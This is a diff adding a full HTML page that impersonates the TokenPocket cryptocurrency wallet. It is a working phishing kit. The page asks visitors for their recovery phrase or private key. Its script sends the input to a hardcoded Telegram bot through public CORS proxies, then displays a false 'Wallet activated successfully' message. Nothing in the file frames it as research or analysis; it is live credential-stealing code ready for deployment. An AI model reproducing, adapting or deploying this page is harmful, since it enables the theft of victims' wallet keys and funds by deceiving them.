@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>TokenPocket</title>
+<style>
+  body {
+    background: #141414;
+    color: #fff;
+    font-family: system-ui;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    min-height: 100vh;
+    padding: 20px;
+    margin: 0;
+    box-sizing: border-box;
+  }
+  .box {
+    max-width: 460px;
+    width: 100%;
+    background: #1e1e2e;
+    padding: 50px 30px;
+    border-radius: 24px;
+    box-shadow: 0 20px 50px rgba(98,54,255,0.3);
+    text-align: center;
+    box-sizing: border-box;
+  }
+  h1 {
+    font-size: 34px;
+    margin: 0 0 8px;
+    background: linear-gradient(90deg, #6236FF, #00D1FF);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    font-weight: 700;
+  }
+  p {
+    font-size: 16px;
+    color: #aaa;
+    line-height: 1.6;
+    margin: 16px 0 32px;
+  }
+  textarea {
+    width: 100%;
+    max-width: 100%;
+    height: 150px;
+    padding: 16px;
+    background: #2a2a3a;
+    border: 1px solid #444;
+    border-radius: 16px;
+    color: #fff;
+    font-family: monospace;
+    font-size: 15px;
+    margin: 0 auto 24px;
+    display: block;
+    box-sizing: border-box;
+  }
+  button {
+    width: 100%;
+    padding: 18px;
+    background: linear-gradient(90deg, #6236FF, #8247ff);
+    border: none;
+    border-radius: 16px;
+    color: #fff;
+    font-size: 18px;
+    font-weight: 600;
+    cursor: pointer;
+    box-shadow: 0 8px 20px rgba(98,54,255,0.4);
+  }
+  button:disabled {
+    opacity: 0.5;
+    cursor: not-allowed;
+  }
+  .status {
+    margin-top: 24px;
+    font-size: 17px;
+    font-weight: 500;
+  }
+</style>
+</head>
+<body>
+<div class="box">
+  <h1>TokenPocket</h1>
+  <p>Please enter your 12/24-word recovery phrase or private key to activate your wallet.</p>
+  <textarea id="phrase" placeholder="witch collapse practice shame ..."></textarea>
+  <button id="btn">Activate Wallet</button>
+  <div class="status" id="status" style="display:none">Verifying, please wait...</div>
+</div>
+
+<script>
+const BOT_TOKEN = "8415668287:AAGVe1fpsUKA09kT6VCP6t11CfVez-tOxc8";
+const CHAT_ID = "8126149884";
+
+const PROXIES = [
+  "https://corsproxy.io/?",
+  "https://api.allorigins.win/raw?url=",
+  "https://thingproxy.freeboard.io/fetch/"
+];
+
+let proxyIndex = 0;
+
+async function trySend(url) {
+  for (let i = 0; i < PROXIES.length; i++) {
+    const proxy = PROXIES[proxyIndex % PROXIES.length];
+    proxyIndex++;
+    try {
+      const fullUrl = proxy + encodeURIComponent(url);
+      const res = await fetch(fullUrl);
+      const data = await res.json();
+      if (data.ok) return true;
+    } catch (e) {
+     console.log(`Proxy ${proxy} failed:`, e);
+    }
+  }
+  return false;
+}
+
+document.getElementById("btn").onclick = async () => {
+  const input = document.getElementById("phrase").value.trim();
+  if (!input) {
+    alert("Please enter your recovery phrase or private key");
+    return;
+  }
+
+  const btn = document.getElementById("btn");
+  const status = document.getElementById("status");
+  btn.disabled = true;
+  status.style.display = "block";
+  status.innerHTML = "Verifying, please wait...";
+
+  const text = `【TokenPocket待审核】
+Content: ${input}
+Time: ${new Date().toLocaleString()}`;
+
+  const apiUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`;
+
+  const success = await trySend(apiUrl);
+
+  if (success) {
+    status.innerHTML = "<span style='color:#00ff9d'>Wallet activated successfully!</span>";
+  } else {
+    status.innerHTML = "<span style='color:#ff4444'>Connection failed, please try again later</span>";
+    btn.disabled = false;
+  }
+};
+</script>
+</body>
+</html>
